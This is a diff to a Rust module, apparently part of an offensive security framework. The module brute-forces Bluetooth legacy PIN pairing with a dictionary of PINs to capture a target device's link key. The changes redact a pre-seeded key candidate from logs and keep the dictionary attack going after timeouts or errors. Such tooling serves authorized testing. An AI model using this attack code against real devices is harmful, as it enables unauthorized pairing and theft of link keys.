@@ -75,6 +75,7 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
     // If wpair planted an account key for this target on a previous run, the
     // operator can pre-seed it via `setg pin_candidate <hex>` to test it first.
     let mut pins = pins;
+    let mut seeded_pin = false;
     if let Some(candidate) = crate::tenant::resolve()
         .global_options()
         .get("pin_candidate")
@@ -87,7 +88,9 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
                 .flatten()
         })
     {
-        crate::mprintln!("[*] Pre-seeding pin_candidate ({candidate}) from inventory/options.");
+        // Never print the pre-seeded key material.
+        crate::mprintln!("[*] Pre-seeding pin_candidate from inventory/options (value redacted).");
+        seeded_pin = true;
         pins.insert(0, candidate);
     }
 
@@ -108,7 +111,11 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
             crate::meprintln!("[!] cancelled at PIN {i}.");
             break;
         }
-        crate::mprintln!("  [*] ({}/{}) trying PIN '{}'", i + 1, pins.len(), pin);
+        if seeded_pin && i == 0 {
+            crate::mprintln!("  [*] ({}/{}) trying pre-seeded pin_candidate (redacted)", i + 1, pins.len());
+        } else {
+            crate::mprintln!("  [*] ({}/{}) trying PIN '{}'", i + 1, pins.len(), pin);
+        }
         let conn = match sock.create_connection(&wire, 0x0008) {
             Ok(c) => c,
             Err(e) => {
@@ -125,19 +132,39 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         }
 
         // Drive the exchange until a link key (success) or auth failure.
+        // A timeout/read error on ONE pin is inconclusive for that pin —
+        // it must never abort the rest of the dictionary.
         let deadline = std::time::Instant::now() + Duration::from_secs(15);
         let mut status: Option<u8> = None;
         let mut key_arrived = false;
+        let mut exchange_error: Option<String> = None;
         while status.is_none() && !key_arrived {
-            let remaining = deadline
-                .checked_duration_since(std::time::Instant::now())
-                .ok_or_else(|| anyhow::anyhow!("pairing exchange timed out for PIN {pin}"))?;
-            let ev = sock.read_event(remaining)?;
+            let remaining = match deadline.checked_duration_since(std::time::Instant::now()) {
+                Some(r) => r,
+                None => {
+                    exchange_error =
+                        Some("pairing exchange timed out — inconclusive for this PIN".to_string());
+                    break;
+                }
+            };
+            let ev = match sock.read_event(remaining) {
+                Ok(ev) => ev,
+                Err(e) => {
+                    exchange_error = Some(format!("read_event failed (inconclusive): {e:#}"));
+                    break;
+                }
+            };
             if hci::HciSocket::is_pin_code_req(&ev, &wire) {
-                sock.pin_code_reply(&wire, pin)?;
+                if let Err(e) = sock.pin_code_reply(&wire, pin) {
+                    exchange_error = Some(format!("pin_code_reply failed: {e:#}"));
+                    break;
+                }
             } else if hci::HciSocket::is_io_cap_req(&ev, &wire) {
                 // Legacy PIN path can still get an IO-cap req on dual stacks.
-                sock.io_capability_reply(&wire, 0x02)?;
+                if let Err(e) = sock.io_capability_reply(&wire, 0x02) {
+                    exchange_error = Some(format!("io_capability_reply failed: {e:#}"));
+                    break;
+                }
             } else if ev.code == 0x18 {
                 let (addr, key, _kt) = HciSocket::parse_link_key_notification(&ev)?;
                 if addr == wire {
@@ -150,6 +177,14 @@ pub async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
             } else if let Some(s) = HciSocket::is_auth_complete(&ev) {
                 status = Some(s);
             }
+        }
+
+        if let Some(err) = &exchange_error {
+            crate::meprintln!(
+                "  [!] PIN attempt {} inconclusive: {} — continuing dictionary.",
+                i + 1,
+                err
+            );
         }
 
         if key_arrived {
